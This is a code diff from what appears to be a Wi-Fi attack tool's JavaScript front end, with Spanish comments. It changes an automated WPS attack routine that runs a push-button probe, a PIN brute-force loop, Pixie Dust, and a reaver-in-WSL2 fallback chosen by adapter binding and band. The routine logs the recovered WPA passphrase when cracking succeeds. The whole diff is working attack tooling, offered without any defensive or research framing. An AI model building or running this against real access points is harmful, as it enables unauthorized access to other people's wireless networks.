@@ -5134,9 +5134,19 @@ window.simpleAttack = async function () {
         }
         let wpsRes = null;
         let pbcTried = false;
+        let bindingState = 'unknown';
+        try {
+          bindingState = await window.__invoke('wps_aic_binding_state').catch(() => 'unknown');
+        } catch (e) {
+          bindingState = 'unknown';
+        }
+        const canNativeWps = bindingState !== 'usbip';
+        if (bindingState === 'usbip') {
+          log('[WPS] AIC no vendor/WinUSB (USBIP/VBoxUSB); salto el ataque nativo y uso Linux reaver (RT73 2,4/AIC 5 GHz).', 'info');
+        }
         try {
           // 1) PBC primero (o único PBC): barato y captura la ventana del botón.
-          if ((pbcOnly || (pbcFirst && canPbc)) && !window._simpleStop) {
+          if (canNativeWps && (pbcOnly || (pbcFirst && canPbc)) && !window._simpleStop) {
             pbcTried = true;
             const pr = await window.__invoke('aic_wps_probe', { bssid, freq: freqMhz, ssid, pin: 'pbc' });
             const pbcWon = !!(pr && (pr.success || pr.pin_first_half_ok || (pr.credential && pr.credential.psk)));
@@ -5145,7 +5155,7 @@ window.simpleAttack = async function () {
             else if (!pbcOnly) log('[WPS] PBC sin PIN/PSK: ' + ((pr && pr.message) || 'sin respuesta'), 'info');
           }
           // 2) Bucle PIN (si hay métodos PIN o no se midieron) cuando PBC no lo resolvió.
-          if (!wpsRes && wantsPinLoop && !window._simpleStop) {
+          if (canNativeWps && !wpsRes && wantsPinLoop && !window._simpleStop) {
             wpsRes = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
           }
           const r = wpsRes;
@@ -5189,7 +5199,7 @@ window.simpleAttack = async function () {
         const pixieOn = wpsCfg.pixieAuto !== false;
         const wpsHadPin = !!(wpsRes && wpsRes.pin);
         const wpsCancelled = !!(wpsRes && wpsRes.cancelled);
-        if (!window._simpleStop && !wpsHadPin && !wpsCancelled && pixieOn) {
+        if (canNativeWps && !window._simpleStop && !wpsHadPin && !wpsCancelled && pixieOn) {
           const stopBtn = $('aic-wps-stop');
           window._aicWpsLoopBusy = true;
           if (stopBtn) stopBtn.disabled = false;
@@ -5222,10 +5232,9 @@ window.simpleAttack = async function () {
         if (pixieRes && pixieRes.success) {
           window.flowResult && window.flowResult('🔑 WPS Pixie: ' + pixieRes.message + ' Se continúa con el handshake.');
         }
-        // Fase Linux automática: reaver en WSL2 con la antena seleccionada
-        // (AIC o RT73), solo 2,4 GHz. Sin caída automática a la otra antena:
-        // un AIC no usable devuelve el error real y se sigue con el handshake.
-        // Config `linux.autoReaver` y `linux.reaverSeconds`.
+        // Fase Linux automática: reaver en WSL2 eligiendo RT73 en 2,4/AIC en 5 GHz
+        // (el AIC 2,4 canal está limitado en este build WSL). Config
+        // `linux.autoReaver` y `linux.reaverSeconds`.
         const linuxCfg = (window._appConfig && window._appConfig.linux) || {};
         if (!window._simpleStop && !wpsHadPin && !wpsCancelled && linuxCfg.autoReaver !== false && ch && ch <= 14) {
           const lsecs = linuxCfg.reaverSeconds || 90;
@@ -5233,8 +5242,8 @@ window.simpleAttack = async function () {
           window._aicWpsLoopBusy = true;
           if (stopBtn) stopBtn.disabled = false;
           try {
-            log('[linux] Fase Linux automática: reaver (Pixie) en WSL2, ' + lsecs + ' s…', 'info');
-            const lr = await window.__invoke('linux_reaver', { bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
+            log('[linux] Fase Linux automática: reaver (Pixie) en WSL2, ' + lsecs + ' s (2,4→RT73)…', 'info');
+            const lr = await window.__invoke('linux_reaver_auto', { bssid, channel: ch, pin: null, pixie: true, seconds: lsecs });
             if (lr && lr.psk) {
               log('✅ Linux reaver: PSK ' + lr.psk, 'ok');
               cracked = true;
